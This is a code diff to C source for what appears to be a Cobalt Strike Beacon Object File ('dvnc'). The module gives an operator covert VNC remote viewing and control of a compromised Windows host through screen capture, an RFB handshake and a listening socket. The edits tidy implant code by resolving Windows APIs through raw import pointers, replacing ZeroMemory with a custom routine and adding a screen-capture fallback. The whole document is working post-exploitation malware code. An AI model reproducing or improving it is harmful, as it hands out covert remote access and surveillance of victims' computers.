@@ -140,13 +140,21 @@ typedef struct
 
 static void *heap_get(SIZE_T size)
 {
-    return VirtualAlloc(NULL, size, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    return ((void *(WINAPI *)(void *, SIZE_T, DWORD, DWORD))__imp_VirtualAlloc)(
+        NULL, size, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
 }
 
 static void heap_drop(void *ptr)
 {
     if (ptr)
-        VirtualFree(ptr, 0, MEM_RELEASE);
+        ((BOOL (WINAPI *)(void *, SIZE_T, DWORD))__imp_VirtualFree)(ptr, 0, MEM_RELEASE);
+}
+
+static void memzero(void *dst, SIZE_T len)
+{
+    unsigned char *cursor = (unsigned char *)dst;
+    while (len--)
+        *cursor++ = 0;
 }
 
 static void close_handle(HANDLE handle)
@@ -424,11 +432,14 @@ static void go_snap(const char *args)
     prev_bmp = ((selectobject_t)api.select_object)(mem_dc, bmp);
     if (!((bitblt_t)api.bit_blt)(mem_dc, 0, 0, screen_w, screen_h, screen_dc, 0, 0, SRCCOPY | CAPTUREBLT))
     {
-        BeaconPrintf(CALLBACK_ERROR, "[dvnc] BitBlt failed\n");
-        goto snap_done;
+        if (!((bitblt_t)api.bit_blt)(mem_dc, 0, 0, screen_w, screen_h, screen_dc, 0, 0, SRCCOPY))
+        {
+            BeaconPrintf(CALLBACK_ERROR, "[dvnc] BitBlt failed\n");
+            goto snap_done;
+        }
     }
 
-    ZeroMemory(&bmi, sizeof(bmi));
+    memzero(&bmi, sizeof(bmi));
     bmi.bmiHeader.biSize = sizeof(BITMAPINFOHEADER);
     bmi.bmiHeader.biWidth = screen_w;
     bmi.bmiHeader.biHeight = -screen_h;
@@ -514,7 +525,7 @@ static void rgb565_capture(vnc_ctx_t *ctx)
     prev_bmp = ((selectobject_t)ctx->api.select_object)(mem_dc, bmp);
     ((bitblt_t)ctx->api.bit_blt)(mem_dc, 0, 0, ctx->screen_w, ctx->screen_h, screen_dc, 0, 0, SRCCOPY | CAPTUREBLT);
 
-    ZeroMemory(&bmi, sizeof(bmi));
+    memzero(&bmi, sizeof(bmi));
     bmi.bmiHeader.biSize = sizeof(BITMAPINFOHEADER);
     bmi.bmiHeader.biWidth = ctx->screen_w;
     bmi.bmiHeader.biHeight = -ctx->screen_h;
@@ -605,7 +616,7 @@ static int rfb_handshake(SOCKET client, vnc_ctx_t *ctx)
         return 0;
     if (buffer[0] != 0x01)
         return 0;
-    ZeroMemory(buffer, 4);
+    memzero(buffer, 4);
     if (!sock_send_all(client, buffer, 4))
         return 0;
     if (!sock_recv_fill(client, buffer, 1))
@@ -842,7 +853,7 @@ static void serve_client(SOCKET client, vnc_ctx_t *ctx)
         ((closesocket_t)__imp_closesocket)(client);
         return;
     }
-    ZeroMemory(ctx->previous, (SIZE_T)ctx->frame_bytes);
+    memzero(ctx->previous, (SIZE_T)ctx->frame_bytes);
     while (running)
     {
         fd_set readfds;
@@ -1016,7 +1027,7 @@ static void go_serve(const char *args)
         BeaconPrintf(CALLBACK_ERROR, "[dvnc] heap failed for context\n");
         return;
     }
-    ZeroMemory(ctx, sizeof(*ctx));
+    memzero(ctx, sizeof(*ctx));
     ctx->api = api;
     ctx->full_control = full_control;
     ctx->port = port;
@@ -1058,7 +1069,7 @@ static void go_serve(const char *args)
     set_opt = (setsockopt_t)api.setsockopt;
     if (set_opt)
         ((setsockopt_t)set_opt)(ctx->listener, SOL_SOCKET, 0x0004, (const char *)&reuse, (int)sizeof(reuse));
-    ZeroMemory(&local, sizeof(local));
+    memzero(&local, sizeof(local));
     local.sin_family = AF_INET;
     local.sin_addr.s_addr = do_htonl(0);
     local.sin_port = do_htons((unsigned short)port);
